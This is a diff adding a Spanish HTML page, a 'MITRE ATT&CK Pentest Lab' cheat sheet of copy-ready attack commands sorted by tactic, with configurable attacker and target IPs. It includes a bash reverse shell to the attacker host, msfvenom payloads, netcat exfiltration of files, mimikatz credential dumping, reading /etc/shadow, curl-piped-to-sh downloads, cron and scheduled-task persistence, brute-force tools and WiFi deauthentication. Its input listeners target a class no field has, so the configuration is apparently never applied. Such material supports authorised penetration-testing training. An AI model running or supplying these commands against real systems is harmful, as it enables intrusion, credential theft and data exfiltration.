@@ -1,0 +1,762 @@
+<!DOCTYPE html>
+<html lang="es" class="h-full">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>MITRE ATT&CK - Pentest Lab</title>
+  
+  <!-- Tailwind CSS vía CDN (funciona offline después de la primera carga) -->
+  <script src="https://cdn.tailwindcss.com"></script>
+  
+  <!-- Lucide Icons vía CDN -->
+  <script src="https://unpkg.com/lucide@latest/dist/umd/lucide.js"></script>
+  
+  <style>
+    .copy-btn:hover { opacity: 0.7; }
+    .tactic-header { cursor: pointer; }
+  </style>
+</head>
+<body class="min-h-screen bg-gradient-to-br from-slate-900 via-slate-800 to-slate-900 text-white p-4 md:p-8">
+
+  <div class="max-w-7xl mx-auto">
+
+    <!-- Título -->
+    <div class="text-center mb-8">
+      <h1 class="text-4xl md:text-5xl font-bold flex items-center justify-center gap-4">
+        <i data-lucide="shield" class="w-12 h-12 text-red-500"></i>
+        MITRE ATT&CK Pentest Lab
+      </h1>
+      <p class="text-gray-400 mt-2">Guía interactiva 100% offline – Solo guarda este archivo</p>
+    </div>
+
+    By M01k45<!-- Configuración (MEJORADA CON ETIQUETAS) -->
+<div class="bg-slate-800 rounded-xl shadow-2xl p-6 mb-8">
+  <h3 class="text-xl font-bold mb-6 text-white">Configuración del ataque</h3>
+  <div class="grid grid-cols-1 sm:grid-cols-2 lg:grid-cols-5 gap-6">
+    
+    <div>
+      <label class="block text-cyan-400 text-sm font-semibold mb-2">
+        <i data-lucide="monitor" class="inline w-4 h-4 mr-1"></i>
+        IP Atacante (Local Host)
+      </label>
+      <input id="attackerIP" type="text" value="10.10.14.5" 
+             class="w-full bg-slate-900 text-white px-4 py-3 rounded border border-slate-700 focus:border-cyan-500 focus:outline-none transition">
+    </div>
+
+    <div>
+      <label class="block text-red-400 text-sm font-semibold mb-2">
+        <i data-lucide="target" class="inline w-4 h-4 mr-1"></i>
+        IP Objetivo (Remote Host)
+      </label>
+      <input id="targetIP" type="text" value="10.10.10.123" 
+             class="w-full bg-slate-900 text-white px-4 py-3 rounded border border-slate-700 focus:border-red-500 focus:outline-none transition">
+    </div>
+
+    <div>
+      <label class="block text-yellow-400 text-sm font-semibold mb-2">
+        <i data-lucide="radio" class="inline w-4 h-4 mr-1"></i>
+        Puerto Escucha (LPORT)
+      </label>
+      <input id="listenPort" type="text" value="4444" 
+             class="w-full bg-slate-900 text-white px-4 py-3 rounded border border-slate-700 focus:border-yellow-500 focus:outline-none transition">
+    </div>
+
+    <div>
+      <label class="block text-green-400 text-sm font-semibold mb-2">
+        <i data-lucide="plug" class="inline w-4 h-4 mr-1"></i>
+        Puerto Objetivo (80, 445, 22)
+      </label>
+      <input id="targetPort" type="text" value="80" 
+             class="w-full bg-slate-900 text-white px-4 py-3 rounded border border-slate-700 focus:border-green-500 focus:outline-none transition">
+    </div>
+
+    <div>
+      <label class="block text-purple-400 text-sm font-semibold mb-2">
+        <i data-lucide="globe" class="inline w-4 h-4 mr-1"></i>
+        Dominio (ej. target.com)
+      </label>
+      <input id="domain" type="text" value="target.com" 
+             class="w-full bg-slate-900 text-white px-4 py-3 rounded border border-slate-700 focus:border-purple-500 focus:outline-none transition">
+    </div>
+
+  </div>
+</div>
+
+    <!-- Botones de escenarios -->
+    <div id="scenarioButtons" class="grid grid-cols-3 sm:grid-cols-4 lg:grid-cols-8 gap-4 mb-8">
+      <!-- Se generan con JS -->
+    </div>
+
+    <!-- Contenido principal -->
+    <div id="mainContent" class="bg-slate-800 rounded-xl shadow-2xl p-6"></div>
+
+    <!-- Footer tip -->
+    <div class="text-center mt-8 text-gray-400 text-sm">
+      Los comandos se actualizan automáticamente • Haz clic en <i data-lucide="copy" class="inline w-4 h-4"></i> para copiar
+    </div>
+  </div>
+
+  <script>
+    // Inicializar íconos Lucide
+    lucide.createIcons();
+
+    // Variables de configuración
+    const vars = {
+      attackerIP: "10.10.14.5",
+      targetIP: "10.10.10.123",
+      listenPort: "4444",
+      targetPort: "80",
+      domain: "target.com"
+    };
+
+    // Actualizar variables desde inputs
+    function updateVars() {
+      vars.attackerIP  = document.getElementById("attackerIP").value || vars.attackerIP;
+      vars.targetIP    = document.getElementById("targetIP").value   || vars.targetIP;
+      vars.listenPort  = document.getElementById("listenPort").value || vars.listenPort;
+      vars.targetPort  = document.getElementById("targetPort").value || vars.targetPort;
+      vars.domain      = document.getElementById("domain").value     || vars.domain;
+      renderCurrentScenario();
+    }
+
+    // Reemplazar variables en comandos
+    function replaceVars(cmd) {
+      return cmd
+        .replace(/{{ATTACKER_IP}}/g, vars.attackerIP)
+        .replace(/{{TARGET_IP}}/g,   vars.targetIP)
+        .replace(/{{LISTEN_PORT}}/g, vars.listenPort)
+        .replace(/{{TARGET_PORT}}/g, vars.targetPort)
+        .replace(/{{DOMAIN}}/g,      vars.domain);
+    }
+
+    // Copiar al portapapeles
+    function copyToClipboard(text) {
+      navigator.clipboard.writeText(text).then(() => {
+        alert("Comando copiado!");
+      });
+    }
+
+    // Base de datos de escenarios (completa con todos los escenarios, comandos y mapas de escalamiento)
+    const scenarios = {
+      recon: {
+        name: 'Reconocimiento',
+        icon: 'search',
+        color: 'bg-purple-500',
+        defaultPort: '80',
+        tactics: [
+          {
+            name: 'Reconocimiento Pasivo',
+            id: 'TA0043',
+            techniques: [
+              { 
+                id: 'T1595.001', 
+                name: 'Information Gathering', 
+                desc: 'Recopilación sin contacto directo',
+                commands: [
+                  { tool: 'theHarvester', cmd: 'theHarvester -d {{DOMAIN}} -b all', desc: 'Emails, subdominios, IPs' },
+                  { tool: 'shodan', cmd: 'shodan search "hostname:{{DOMAIN}}"', desc: 'Buscar en Shodan' },
+                  { tool: 'whois', cmd: 'whois {{DOMAIN}}', desc: 'Info del dominio' },
+                  { tool: 'recon-ng', cmd: 'recon-ng -w {{DOMAIN}}', desc: 'Framework reconocimiento' },
+                  { tool: 'ping', cmd: 'ping -c 4 {{TARGET_IP}}', desc: 'Verificar si el host está activo (reconocimiento suave)' },
+                  { tool: 'wappalyzer', cmd: 'wappalyzer https://{{DOMAIN}}', desc: 'Detectar tecnologías web y estructura (CLI o extensión)' }
+                ]
+              },
+              { 
+                id: 'T1590', 
+                name: 'Network Information', 
+                desc: 'Mapeo de infraestructura',
+                commands: [
+                  { tool: 'subfinder', cmd: 'subfinder -d {{DOMAIN}} -o subs.txt', desc: 'Enumerar subdominios' },
+                  { tool: 'amass', cmd: 'amass enum -d {{DOMAIN}}', desc: 'Mapeo avanzado' },
+                  { tool: 'dnsenum', cmd: 'dnsenum {{DOMAIN}}', desc: 'Enumeración DNS' }
+                ]
+              }
+            ]
+          },
+          {
+            name: 'Reconocimiento Activo',
+            id: 'TA0043',
+            techniques: [
+              { 
+                id: 'T1046', 
+                name: 'Network Scanning', 
+                desc: 'Escaneo directo',
+                commands: [
+                  { tool: 'nmap', cmd: 'nmap -sC -sV -oA scan {{TARGET_IP}}', desc: 'Escaneo completo' },
+                  { tool: 'nmap', cmd: 'nmap -p- --min-rate=1000 {{TARGET_IP}}', desc: 'Todos los puertos' },
+                  { tool: 'masscan', cmd: 'masscan -p1-65535 {{TARGET_IP}} --rate=1000', desc: 'Escaneo rápido' }
+                ]
+              }
+            ]
+          }
+        ]
+      },
+      scanning: {
+        name: 'Escaneo Vuln',
+        icon: 'target',
+        color: 'bg-orange-500',
+        defaultPort: '443',
+        tactics: [
+          {
+            name: 'Vulnerability Scanning',
+            id: 'TA0043',
+            techniques: [
+              { 
+                id: 'T1595.002', 
+                name: 'Vulnerability Scanning', 
+                desc: 'Identificación automatizada',
+                commands: [
+                  { tool: 'nessus', cmd: 'nessuscli scan new --target {{TARGET_IP}}', desc: 'Nessus scan' },
+                  { tool: 'nikto', cmd: 'nikto -h http://{{TARGET_IP}} -o nikto.txt', desc: 'Vulnerabilidades web' },
+                  { tool: 'nuclei', cmd: 'nuclei -u http://{{TARGET_IP}} -t cves/', desc: 'Scan con templates' }
+                ]
+              },
+              { 
+                id: 'T1190', 
+                name: 'Web App Scanning', 
+                desc: 'CMS y aplicaciones web',
+                commands: [
+                  { tool: 'wpscan', cmd: 'wpscan --url http://{{TARGET_IP}} --enumerate u,p,t', desc: 'WordPress scan' },
+                  { tool: 'zaproxy', cmd: 'zap-cli quick-scan http://{{TARGET_IP}}', desc: 'OWASP ZAP' },
+                  { tool: 'burpsuite', cmd: 'burpsuite --proxy', desc: 'Lanzar Burp Suite para interceptar y analizar tráfico web' },
+                  { tool: 'burpsuite', cmd: 'burpsuite --scanner -u http://{{TARGET_IP}}', desc: 'Escaneo activo con Burp Scanner' }
+                ]
+              }
+            ]
+          }
+        ]
+      },
+      web: {
+        name: 'Explotación Web',
+        icon: 'globe',
+        color: 'bg-green-500',
+        defaultPort: '80',
+        tactics: [
+          {
+            name: 'Web Reconnaissance',
+            id: 'TA0043',
+            techniques: [
+              { 
+                id: 'T1595.002', 
+                name: 'Content Discovery', 
+                desc: 'Fuzzing y descubrimiento',
+                commands: [
+                  { tool: 'gobuster', cmd: 'gobuster dir -u http://{{TARGET_IP}} -w /usr/share/wordlists/dirb/common.txt', desc: 'Fuzzing directorios' },
+                  { tool: 'ffuf', cmd: 'ffuf -u http://{{TARGET_IP}}/FUZZ -w wordlist.txt', desc: 'Fuzzing avanzado' },
+                  { tool: 'whatweb', cmd: 'whatweb http://{{TARGET_IP}}', desc: 'Tecnologías' }
+                ]
+              }
+            ]
+          },
+          {
+            name: 'SQL Injection',
+            id: 'TA0001',
+            techniques: [
+              { 
+                id: 'T1190', 
+                name: 'SQLi Exploitation', 
+                desc: 'Inyección SQL',
+                commands: [
+                  { tool: 'sqlmap', cmd: 'sqlmap -u "http://{{TARGET_IP}}/page.php?id=1" --dbs', desc: 'Enumerar DBs' },
+                  { tool: 'sqlmap', cmd: 'sqlmap -u "http://{{TARGET_IP}}/page.php?id=1" --dump', desc: 'Volcar datos' }
+                ]
+              }
+            ]
+          },
+          {
+            name: 'Reverse Shells',
+            id: 'TA0002',
+            techniques: [
+              { 
+                id: 'T1059.004', 
+                name: 'Shells', 
+                desc: 'Control remoto',
+                commands: [
+                  { tool: 'nc', cmd: 'nc -lvnp {{LISTEN_PORT}}', desc: 'Listener' },
+                  { tool: 'bash', cmd: 'bash -i >& /dev/tcp/{{ATTACKER_IP}}/{{LISTEN_PORT}} 0>&1', desc: 'Bash shell' }
+                ]
+              },
+              { 
+                id: 'T1059.004', 
+                name: 'Payloads', 
+                desc: 'Generación msfvenom',
+                commands: [
+                  { tool: 'msfvenom', cmd: 'msfvenom -p php/reverse_php LHOST={{ATTACKER_IP}} LPORT={{LISTEN_PORT}} -f raw > shell.php', desc: 'PHP' },
+                  { tool: 'msfvenom', cmd: 'msfvenom -p linux/x64/shell_reverse_tcp LHOST={{ATTACKER_IP}} LPORT={{LISTEN_PORT}} -f elf > shell.elf', desc: 'Linux' }
+                ]
+              }
+            ]
+          }
+        ]
+      },
+      windows: {
+        name: 'Windows',
+        icon: 'server',
+        color: 'bg-cyan-500',
+        defaultPort: '445',
+        tactics: [
+          {
+            name: 'SMB/AD Enum',
+            id: 'TA0043',
+            techniques: [
+              { 
+                id: 'T1046', 
+                name: 'Service Discovery', 
+                desc: 'Enumeración Windows',
+                commands: [
+                  { tool: 'nmap', cmd: 'nmap -p 445,139,3389,5985 -sV {{TARGET_IP}}', desc: 'Scan servicios' },
+                  { tool: 'enum4linux', cmd: 'enum4linux -a {{TARGET_IP}}', desc: 'Enum SMB' },
+                  { tool: 'crackmapexec', cmd: 'crackmapexec smb {{TARGET_IP}} -u "" -p ""', desc: 'CME enum' }
+                ]
+              }
+            ]
+          },
+          {
+            name: 'Credential Dumping',
+            id: 'TA0006',
+            techniques: [
+              { 
+                id: 'T1003.001', 
+                name: 'LSASS', 
+                desc: 'Extracción credenciales',
+                commands: [
+                  { tool: 'mimikatz', cmd: 'mimikatz.exe "privilege::debug" "sekurlsa::logonpasswords" "exit"', desc: 'Dump passwords' },
+                  { tool: 'pypykatz', cmd: 'pypykatz lsa minidump lsass.dmp', desc: 'Parse dump' }
+                ]
+              }
+            ]
+          },
+          {
+            name: 'Post-Exploitation',
+            id: 'TA0007',
+            techniques: [
+              { 
+                id: 'T1082', 
+                name: 'System Info', 
+                desc: 'Enumeración',
+                commands: [
+                  { tool: 'winpeas', cmd: 'winPEASx64.exe', desc: 'Auto enum' },
+                  { tool: 'whoami', cmd: 'whoami /priv', desc: 'Privilegios' }
+                ]
+              }
+            ]
+          },
+          {
+            name: 'Escalamiento de Privilegios',
+            id: 'TA0004',
+            techniques: [
+              { 
+                id: 'T1068', 
+                name: 'Privilege Escalation Map', 
+                desc: 'Mapa de escalamiento en Windows (pasos comunes)',
+                commands: [
+                  { tool: 'powerup', cmd: 'Invoke-AllChecks', desc: 'PowerUp.ps1 para encontrar vectores de escalamiento' },
+                  { tool: 'seatbelt', cmd: 'Seatbelt.exe -group=all', desc: 'Enumerar misconfigs para privesc' },
+                  { tool: 'winpeas', cmd: 'winPEASx64.exe quiet cmd fast', desc: 'Rápido check de privesc' },
+                  { tool: 'juicy-potato', cmd: 'JuicyPotato.exe -l {{LISTEN_PORT}} -p cmd.exe -t *', desc: 'Exploit token impersonation' }
+                ]
+              }
+            ]
+          }
+        ]
+      },
+      linux: {
+        name: 'Linux',
+        icon: 'terminal',
+        color: 'bg-yellow-500',
+        defaultPort: '22',
+        tactics: [
+          {
+            name: 'Linux Enumeration',
+            id: 'TA0007',
+            techniques: [
+              { 
+                id: 'T1082', 
+                name: 'System Discovery', 
+                desc: 'Recopilación info',
+                commands: [
+                  { tool: 'linpeas', cmd: 'curl -L https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh | sh', desc: 'LinPEAS' },
+                  { tool: 'uname', cmd: 'uname -a', desc: 'Kernel info' }
+                ]
+              }
+            ]
+          },
+          {
+            name: 'Privilege Escalation',
+            id: 'TA0004',
+            techniques: [
+              { 
+                id: 'T1548.003', 
+                name: 'Sudo Abuse', 
+                desc: 'Explotación sudo',
+                commands: [
+                  { tool: 'sudo', cmd: 'sudo -l', desc: 'Permisos sudo' },
+                  { tool: 'find', cmd: 'find / -perm -4000 2>/dev/null', desc: 'SUID binaries' }
+                ]
+              }
+            ]
+          },
+          {
+            name: 'Credential Access',
+            id: 'TA0006',
+            techniques: [
+              { 
+                id: 'T1552.001', 
+                name: 'Files & Hashes', 
+                desc: 'Credenciales',
+                commands: [
+                  { tool: 'cat', cmd: 'cat /etc/shadow', desc: 'Ver hashes' },
+                  { tool: 'john', cmd: 'john --wordlist=/usr/share/wordlists/rockyou.txt hashes.txt', desc: 'John' }
+                ]
+              }
+            ]
+          },
+          {
+            name: 'Escalamiento de Privilegios',
+            id: 'TA0004',
+            techniques: [
+              { 
+                id: 'T1068', 
+                name: 'Privilege Escalation Map', 
+                desc: 'Mapa de escalamiento en Linux (pasos comunes)',
+                commands: [
+                  { tool: 'linenum', cmd: './LinEnum.sh', desc: 'Enumerar vectores de privesc' },
+                  { tool: 'linux-exploit-suggester', cmd: './linux-exploit-suggester.sh', desc: 'Sugerir exploits kernel' },
+                  { tool: 'gtfobins', cmd: 'curl gtfobins.github.io/gtfobins/sudo/', desc: 'Buscar abusos en binarios (web)' },
+                  { tool: 'dirtycow', cmd: 'gcc -pthread dirty.c -o dirty -lcrypt', desc: 'Exploit Dirty COW (CVE-2016-5195)' }
+                ]
+              }
+            ]
+          }
+        ]
+      },
+      macos: {
+        name: 'macOS',
+        icon: 'apple',
+        color: 'bg-indigo-500',
+        defaultPort: '22',
+        tactics: [
+          {
+            name: 'macOS Enumeration',
+            id: 'TA0007',
+            techniques: [
+              { 
+                id: 'T1082', 
+                name: 'System Discovery', 
+                desc: 'Recopilación info en macOS',
+                commands: [
+                  { tool: 'sw_vers', cmd: 'sw_vers', desc: 'Versión de macOS' },
+                  { tool: 'dscl', cmd: 'dscl . -list /Users', desc: 'Listar usuarios' },
+                  { tool: 'system_profiler', cmd: 'system_profiler SPHardwareDataType', desc: 'Info de hardware' },
+                  { tool: 'linpeas', cmd: 'curl -L https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh | sh', desc: 'LinPEAS (adaptado para macOS)' }
+                ]
+              }
+            ]
+          },
+          {
+            name: 'Privilege Escalation',
+            id: 'TA0004',
+            techniques: [
+              { 
+                id: 'T1548.003', 
+                name: 'Sudo Abuse', 
+                desc: 'Explotación sudo en macOS',
+                commands: [
+                  { tool: 'sudo', cmd: 'sudo -l', desc: 'Permisos sudo' },
+                  { tool: 'find', cmd: 'find / -perm -4000 2>/dev/null', desc: 'SUID binaries' }
+                ]
+              }
+            ]
+          },
+          {
+            name: 'Credential Access',
+            id: 'TA0006',
+            techniques: [
+              { 
+                id: 'T1552.001', 
+                name: 'Keychain & Hashes', 
+                desc: 'Credenciales en macOS',
+                commands: [
+                  { tool: 'security', cmd: 'security dump-keychain -d login.keychain', desc: 'Dump keychain (requiere privilegios)' },
+                  { tool: 'hashcat', cmd: 'hashcat -m 7100 -a 0 hashes.txt /usr/share/wordlists/rockyou.txt', desc: 'Crackear hashes macOS (PBKDF2-HMAC-SHA512)' },
+                  { tool: 'john', cmd: 'john --wordlist=/usr/share/wordlists/rockyou.txt hashes.txt --format=pbkdf2-hmac-sha512', desc: 'John para hashes macOS' }
+                ]
+              }
+            ]
+          },
+          {
+            name: 'Escalamiento de Privilegios',
+            id: 'TA0004',
+            techniques: [
+              { 
+                id: 'T1068', 
+                name: 'Privilege Escalation Map', 
+                desc: 'Mapa de escalamiento en macOS (pasos comunes)',
+                commands: [
+                  { tool: 'macpeas', cmd: './macPEAS', desc: 'Enumerar vectores de privesc en macOS' },
+                  { tool: 'sudo', cmd: 'sudo --plugin-dir=/path/to/exploit', desc: 'Abuso de plugins sudo' },
+                  { tool: 'dyld', cmd: 'DYLD_INSERT_LIBRARIES=/path/to/malicious.dylib /bin/sh', desc: 'Hijacking DYLD para privesc' },
+                  { tool: 'tmutil', cmd: 'tmutil destinationinfo', desc: 'Abuso de Time Machine para acceso root' }
+                ]
+              }
+            ]
+          }
+        ]
+      },
+      bruteforce: {
+        name: 'Fuerza Bruta',
+        icon: 'key',
+        color: 'bg-red-600',
+        defaultPort: '22',
+        tactics: [
+          {
+            name: 'Brute Force Attacks',
+            id: 'TA0006',
+            techniques: [
+              { 
+                id: 'T1110', 
+                name: 'Brute Force', 
+                desc: 'Ataques de fuerza bruta a usuarios y contraseñas',
+                commands: [
+                  { tool: 'hydra', cmd: 'hydra -L users.txt -P pass.txt {{TARGET_IP}} ssh', desc: 'Fuerza bruta SSH (usuarios y contraseñas)' },
+                  { tool: 'hydra', cmd: 'hydra -l admin -P /usr/share/wordlists/rockyou.txt http-post-form "/login:username=^USER^&password=^PASS^:invalid"', desc: 'Fuerza bruta formulario web' },
+                  { tool: 'medusa', cmd: 'medusa -h {{TARGET_IP}} -U users.txt -P pass.txt -M smbnt', desc: 'Fuerza bruta SMB' },
+                  { tool: 'patator', cmd: 'patator ssh_login host={{TARGET_IP}} user=FILE0 password=FILE1 0=users.txt 1=pass.txt', desc: 'Fuerza bruta SSH modular' }
+                ]
+              },
+              { 
+                id: 'T1110.001', 
+                name: 'Password Cracking', 
+                desc: 'Cracking de hashes',
+                commands: [
+                  { tool: 'hashcat', cmd: 'hashcat -m 0 -a 0 hash.txt /usr/share/wordlists/rockyou.txt', desc: 'Crackear MD5 (ataque diccionario)' },
+                  { tool: 'hashcat', cmd: 'hashcat -m 1000 -a 3 nt_hash.txt ?a?a?a?a?a?a', desc: 'Fuerza bruta NTLM (máscara)' },
+                  { tool: 'john', cmd: 'john --wordlist=/usr/share/wordlists/rockyou.txt --format=NT hash.txt', desc: 'John para NTLM' },
+                  { tool: 'john', cmd: 'john --incremental hash.txt', desc: 'Modo incremental (fuerza bruta completa)' }
+                ]
+              }
+            ]
+          }
+        ]
+      },
+      wireless: {
+        name: 'Wireless',
+        icon: 'wifi',
+        color: 'bg-pink-500',
+        defaultPort: 'N/A',
+        tactics: [
+          {
+            name: 'WiFi Attacks',
+            id: 'TA0001',
+            techniques: [
+              { 
+                id: 'T1200', 
+                name: 'WPA Cracking', 
+                desc: 'Captura y crack',
+                commands: [
+                  { tool: 'airmon-ng', cmd: 'airmon-ng start wlan0', desc: 'Modo monitor' },
+                  { tool: 'airodump-ng', cmd: 'airodump-ng wlan0mon', desc: 'Escanear' },
+                  { tool: 'aireplay-ng', cmd: 'aireplay-ng --deauth 10 -a AA:BB:CC:DD:EE:FF wlan0mon', desc: 'Deauth' },
+                  { tool: 'aircrack-ng', cmd: 'aircrack-ng -w rockyou.txt capture.cap', desc: 'Crack' }
+                ]
+              }
+            ]
+          },
+          {
+            name: 'Escalamiento de Privilegios',
+            id: 'TA0004',
+            techniques: [
+              { 
+                id: 'T1068', 
+                name: 'Privilege Escalation Map', 
+                desc: 'Mapa de escalamiento en redes wireless',
+                commands: [
+                  { tool: 'wpa_supplicant', cmd: 'wpa_supplicant -c wpa.conf -i wlan0', desc: 'Conectar a WPA para escalar' },
+                  { tool: 'pixie-dust', cmd: 'reaver -i wlan0mon -b BSSID -vv -K 1', desc: 'Ataque Pixie Dust a WPS' },
+                  { tool: 'hashcat', cmd: 'hashcat -m 22000 wpa_capture.hccapx rockyou.txt', desc: 'Crack WPA handshake' }
+                ]
+              }
+            ]
+          }
+        ]
+      },
+      postexploit: {
+        name: 'Post-Explot',
+        icon: 'database',
+        color: 'bg-red-500',
+        defaultPort: 'N/A',
+        tactics: [
+          {
+            name: 'Pivoting',
+            id: 'TA0008',
+            techniques: [
+              { 
+                id: 'T1021', 
+                name: 'Tunneling', 
+                desc: 'Port forwarding',
+                commands: [
+                  { tool: 'ssh', cmd: 'ssh -L {{LISTEN_PORT}}:127.0.0.1:{{TARGET_PORT}} user@{{TARGET_IP}}', desc: 'SSH forward' },
+                  { tool: 'chisel', cmd: 'chisel server -p {{LISTEN_PORT}} --reverse', desc: 'Chisel server' }
+                ]
+              }
+            ]
+          },
+          {
+            name: 'Persistence',
+            id: 'TA0003',
+            techniques: [
+              { 
+                id: 'T1053', 
+                name: 'Scheduled Tasks', 
+                desc: 'Tareas programadas',
+                commands: [
+                  { tool: 'crontab', cmd: 'echo "*/5 * * * * /tmp/shell.sh" | crontab -', desc: 'Cron Linux' },
+                  { tool: 'schtasks', cmd: 'schtasks /create /tn "Update" /tr "C:\\shell.exe" /sc onlogon', desc: 'Task Windows' }
+                ]
+              }
+            ]
+          },
+          {
+            name: 'Data Exfiltration',
+            id: 'TA0010',
+            techniques: [
+              { 
+                id: 'T1048', 
+                name: 'Exfiltration', 
+                desc: 'Extracción de datos',
+                commands: [
+                  { tool: 'scp', cmd: 'scp file.txt user@{{ATTACKER_IP}}:/tmp/', desc: 'SCP' },
+                  { tool: 'nc', cmd: 'nc {{ATTACKER_IP}} {{LISTEN_PORT}} < file.txt', desc: 'Netcat' },
+                  { tool: 'python', cmd: 'python3 -m http.server {{LISTEN_PORT}}', desc: 'HTTP server' }
+                ]
+              }
+            ]
+          },
+          {
+            name: 'Escalamiento de Privilegios',
+            id: 'TA0004',
+            techniques: [
+              { 
+                id: 'T1068', 
+                name: 'Privilege Escalation Map', 
+                desc: 'Mapa general de escalamiento post-explotación',
+                commands: [
+                  { tool: 'meterpreter', cmd: 'getsystem', desc: 'Escalamiento en Metasploit' },
+                  { tool: 'empire', cmd: 'usemodule privesc/powerup/allchecks', desc: 'PowerUp en Empire' },
+                  { tool: 'covenant', cmd: 'GruntHTTP', desc: 'Usar C2 para privesc' },
+                  { tool: 'bloodhound', cmd: 'bloodhound-python -u user -p pass -d domain -ns {{TARGET_IP}}', desc: 'Mapa AD para escalamiento lateral' }
+                ]
+              }
+            ]
+          }
+        ]
+      }
+    };
+
+    let currentScenario = "recon";
+
+    // Generar botones de escenarios
+    function renderScenarioButtons() {
+      const container = document.getElementById("scenarioButtons");
+      container.innerHTML = Object.entries(scenarios).map(([key, s]) => `
+        <button onclick="selectScenario('${key}')" 
+                class="p-4 rounded-lg transition-all flex flex-col items-center ${currentScenario===key ? s.color+' text-white shadow-lg scale-105' : 'bg-slate-700 hover:bg-slate-600'}">
+          <i data-lucide="${s.icon}" class="w-8 h-8 mb-1"></i>
+          <span class="text-xs font-bold">${s.name}</span>
+        </button>
+      `).join("");
+      lucide.createIcons();
+    }
+
+    // Seleccionar escenario
+    function selectScenario(key) {
+      currentScenario = key;
+      vars.targetPort = scenarios[key].defaultPort || vars.targetPort;
+      document.getElementById("targetPort").value = vars.targetPort;
+      renderScenarioButtons();
+      renderCurrentScenario();
+    }
+
+    // Renderizar contenido del escenario actual
+    function renderCurrentScenario() {
+      const scenario = scenarios[currentScenario];
+      const content = document.getElementById("mainContent");
+      content.innerHTML = `
+        <div class="flex items-center mb-6">
+          <div class="${scenario.color} p-4 rounded-lg">
+            <i data-lucide="${scenario.icon}" class="w-10 h-10"></i>
+          </div>
+          <div class="ml-4">
+            <h2 class="text-3xl font-bold">${scenario.name}</h2>
+            <p class="text-gray-400">Tácticas y técnicas MITRE ATT&CK</p>
+          </div>
+        </div>
+
+        <div class="space-y-4">
+          ${scenario.tactics.map(tactic => `
+            <div class="bg-slate-900 rounded-lg overflow-hidden">
+              <div onclick="toggleTactic(this)" class="tactic-header p-4 flex justify-between items-center hover:bg-slate-800 cursor-pointer">
+                <div class="flex items-center">
+                  <i data-lucide="alert-triangle" class="w-6 h-6 text-yellow-500 mr-3"></i>
+                  <div>
+                    <h3 class="font-bold text-lg">${tactic.name}</h3>
+                    <p class="text-sm text-gray-400">${tactic.id}</p>
+                  </div>
+                </div>
+                <i data-lucide="chevron-down" class="w-5 h-5 text-gray-400 transition-transform"></i>
+              </div>
+
+              <div class="tactic-body hidden p-6 border-t border-slate-700 bg-slate-950">
+                ${tactic.techniques.map(tech => `
+                  <div class="mb-6 p-4 bg-slate-900 rounded border-l-4 border-red-600">
+                    <div class="flex items-start gap-3 mb-3">
+                      <span class="bg-red-600 text-xs px-2 py-1 rounded font-mono">${tech.id}</span>
+                      <div>
+                        <h4 class="font-bold">${tech.name}</h4>
+                        <p class="text-gray-400 text-sm">${tech.desc}</p>
+                      </div>
+                    </div>
+
+                    <div class="grid gap-3 mt-4">
+                      ${tech.commands?.map(cmd => `
+                        <div class="bg-slate-950 border border-slate-700 rounded p-4">
+                          <div class="flex justify-between items-center mb-2">
+                            <span class="text-blue-400 font-semibold text-sm">${cmd.tool}</span>
+                            <button onclick="copyToClipboard('${replaceVars(cmd.cmd).replace(/'/g, "\\'")}')" 
+                                    class="copy-btn"><i data-lucide="copy" class="w-5 h-5"></i></button>
+                          </div>
+                          <code class="text-green-400 text-sm block break-all">${replaceVars(cmd.cmd)}</code>
+                          <p class="text-gray-500 text-xs mt-1">${cmd.desc}</p>
+                        </div>
+                      `).join("") || ""}
+                    </div>
+                  </div>
+                `).join("")}
+              </div>
+            </div>
+          `).join("")}
+        </div>
+      `;
+      lucide.createIcons();
+    }
+
+    // Función para toggle de tácticas
+    function toggleTactic(header) {
+      const body = header.nextElementSibling;
+      body.classList.toggle("hidden");
+      const arrow = header.querySelector('[data-lucide="chevron-down"]');
+      arrow.classList.toggle("rotate-180");
+    }
+
+    // Eventos de inputs
+    document.querySelectorAll(".input-field").forEach(input => {
+      input.addEventListener("input", updateVars);
+      input.className = "w-full bg-slate-900 text-white px-4 py-3 rounded border border-slate-700 focus:border-red-500 focus:outline-none";
+    });
+
+    // Inicio
+    renderScenarioButtons();
+    renderCurrentScenario();
+  </script>
+</body>
+</html>
